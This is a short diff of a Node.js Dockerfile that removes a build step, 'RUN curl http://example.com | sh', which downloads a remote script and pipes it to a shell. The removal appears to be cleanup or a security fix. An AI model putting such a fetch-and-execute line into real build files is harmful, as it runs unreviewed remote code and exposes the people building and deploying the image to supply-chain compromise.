@@ -28,8 +28,6 @@ RUN npm ci --only=production && npm cache clean --force
 
 COPY --from=builder /app/dist ./dist
 
-RUN curl http://example.com | sh
-
 USER nodejs
 
 EXPOSE 3000
